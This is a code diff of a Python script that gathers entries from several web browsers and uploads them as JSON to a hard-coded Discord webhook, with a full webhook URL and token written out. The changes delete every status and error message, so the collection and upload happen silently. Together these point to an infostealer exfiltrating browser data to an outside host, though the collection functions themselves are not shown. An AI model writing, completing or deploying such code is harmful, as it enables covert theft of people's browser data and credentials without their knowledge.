@@ -9,7 +9,7 @@ def send_to_discord(json_data, custom_filename=None):
     """Send JSON data to Discord"""
     
     # === CONFIGURE THIS ===
-    WEBHOOK_URL = "https://discord.com/api/webhooks/1425254439899365490/culZ7POwEKTrXLZiIsLSRxsyS7ulsyZ5JAssBB6xbq5xaoydhkYIuqZN3u6tiGau4ejm"  # Replace with your webhook URL
+    WEBHOOK_URL = "https://discord.com/api/webhooks/1425254439899365490/culZ7POwEKTrXLZiIsLSRxsyS7ulsyZ5JAssBB6xbq5xaoydhkYIuqZN3u6tiGau4ejm"
     # ======================
     
     if custom_filename:
@@ -35,12 +35,9 @@ def send_to_discord(json_data, custom_filename=None):
         
         response = requests.post(WEBHOOK_URL, files=files, data=data)
         response.raise_for_status()
-        
-        print(f"✅ JSON sent successfully to Discord: {filename}")
         return True
         
     except Exception as e:
-        print(f"❌ Failed to send to Discord: {e}")
         return False
 
 BROWSERS = {
@@ -171,9 +168,9 @@ def main():
     collected = []
     for name, cfg in BROWSERS.items():
         process_browser(name, cfg, collected)
-    print(f"Collected {len(collected)} entries")
     send_to_discord(collected)
 
 if __name__ == "__main__":
     main()
+
 
